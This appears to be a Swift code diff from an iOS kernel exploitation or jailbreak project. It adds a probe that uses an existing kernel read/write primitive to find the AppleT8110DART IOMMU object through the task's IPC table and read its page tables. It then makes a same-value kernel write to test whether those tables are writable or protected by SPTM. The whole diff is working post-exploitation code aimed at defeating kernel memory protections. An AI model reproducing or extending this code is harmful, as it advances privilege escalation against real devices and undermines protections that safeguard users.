@@ -207,6 +207,12 @@ final class AGXUATProbe {
         let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
         emit(String(format: "kernbase=0x%llx slide=0x%llx", kernbase, slide))
 
+        if step == 7 {
+            focusedDART()
+            emit("FOCUS: done")
+            return
+        }
+
         if step == 6 {
             focusedFirmware()
             emit("FOCUS: done")
@@ -2298,6 +2304,95 @@ final class AGXUATProbe {
     /// Focused firmware read: RTBuddy(SIO) node -> +0x21e0 -> segment table ->
     /// physical address -> kernel linear map (`phystokv`) -> bytes compared
     /// with the actual firmware file. Prints ~12 lines, nothing else.
+    /// Focused DART test: validate the AppleT8110DART object, read the
+    /// instance array, then a single no-op PTE write (same value) with
+    /// read-back. If the tables are EL1-writable the DART route is alive;
+    /// if it faults or reverts, SPTM owns them. Pre-write lines are fsynced.
+    private func focusedDART() {
+        emit("DARTF: start")
+        guard laramgr.shared.dsready else { emit("DARTF: KRW not ready"); return }
+        parkKRW()
+        guard loadIOKit() else { emit("DARTF: no IOKit"); return }
+        let slide = ds_get_kernel_slide()
+        let task = ds_get_our_task()
+        guard ds_isvalid(task), plausibleHeapVA(task) else {
+            emit("DARTF: bad task")
+            return
+        }
+        let space = ds_kreadptr(task &+ IPC.taskItkSpace)
+        guard space != 0, ds_isvalid(space), plausibleHeapVA(space),
+              let table = ipcTable(space: space) else {
+            emit("DARTF: no ipc space/table")
+            return
+        }
+        var held: [UInt32] = []
+        defer {
+            for h in held { _ = ioObjectRelease?(h) }
+            parkKRW()
+        }
+        let d = resolveMatched("AppleT8110DART", pathNeedle: "dart-sio",
+                               table: table, label: "DART", held: &held)
+        guard let obj = validateNode(d.node, port: d.port, label: "DART") else {
+            emit("DARTF: node rejected")
+            return
+        }
+        let vp = ds_kreadptr(obj)
+        let expected = 0xffff_fff0_07d6_32d8 &+ slide
+        emit(String(format: "DARTF: obj=0x%llx vp=0x%llx expected=0x%llx %@",
+                    obj, vp, expected, vp == expected ? "MATCH" : "no-match"))
+        let n9b0 = safeKread32(obj &+ 0x9b0) ?? 0
+        let ninst = safeKread32(obj &+ 0x9b4) ?? 0
+        let npages = safeKread32(obj &+ 0x9b8) ?? 0
+        let n9bc = safeKread32(obj &+ 0x9bc) ?? 0
+        let n9c0 = safeKread32(obj &+ 0x9c0) ?? 0
+        let n9c4 = safeKread32(obj &+ 0x9c4) ?? 0
+        let arrRaw = ds_kread64(obj &+ 0xc98)
+        let arr = ds_kreadptr(obj &+ 0xc98)
+        emit(String(format: "DARTF: 9b0=0x%x 9b4=0x%x 9b8=0x%x 9bc=0x%x 9c0=0x%x 9c4=0x%x",
+                    n9b0, ninst, npages, n9bc, n9c0, n9c4))
+        emit(String(format: "DARTF: arr_raw=0x%llx arr=0x%llx", arrRaw, arr))
+        guard vp == expected else {
+            emit("DARTF: identity mismatch -> no write")
+            return
+        }
+        guard ninst > 0, ninst <= 64, arr != 0, ds_isvalid(arr),
+              zoneVA(arr) || kernelStatic(arr) else {
+            emit("DARTF: implausible count/array -> no write")
+            return
+        }
+        var i = 0
+        while i < Int(min(ninst, 4)) {
+            let base = arr &+ UInt64(i) &* 0x20
+            let ptRaw = ds_kread64(base &+ 0x10)
+            let pt = ds_kreadptr(base &+ 0x10)
+            let f0 = ds_kread64(base)
+            let f8 = ds_kread64(base &+ 8)
+            let f18 = ds_kread64(base &+ 0x18)
+            emit(String(format: "DARTF: i%d +0=0x%llx +8=0x%llx pt_raw=0x%llx pt=0x%llx +18=0x%llx",
+                        i, f0, f8, ptRaw, pt, f18))
+            i += 1
+        }
+
+        let inst = ds_kreadptr(arr)
+        guard inst != 0, ds_isvalid(inst),
+              zoneVA(inst) || kernelStatic(inst) else { return }
+        let pt = ds_kreadptr(inst &+ 0x10)
+        guard pt != 0, ds_isvalid(pt), zoneVA(pt) || kernelStatic(pt),
+              (pt & 0x3fff) == 0 else {
+            emit("DARTF: no plausible page table KVA -> no write")
+            return
+        }
+        let pte0 = safeKread(pt) ?? 0
+        let pte1 = safeKread(pt &+ 8) ?? 0
+        emit(String(format: "DARTF: pt=0x%llx pte0=0x%llx pte1=0x%llx",
+                    pt, pte0, pte1))
+        emit("DARTF: noop write pte0 (same value)")
+        ds_kwrite64(pt, pte0)
+        let back = safeKread(pt) ?? 0
+        emit(String(format: "DARTF: readback=0x%llx %@",
+                    back, back == pte0 ? "STABLE" : "REVERTED"))
+    }
+
     private func focusedFirmware() {
         emit("FWFOCUS: start")
         guard laramgr.shared.dsready else { emit("FWFOCUS: KRW not ready"); return }
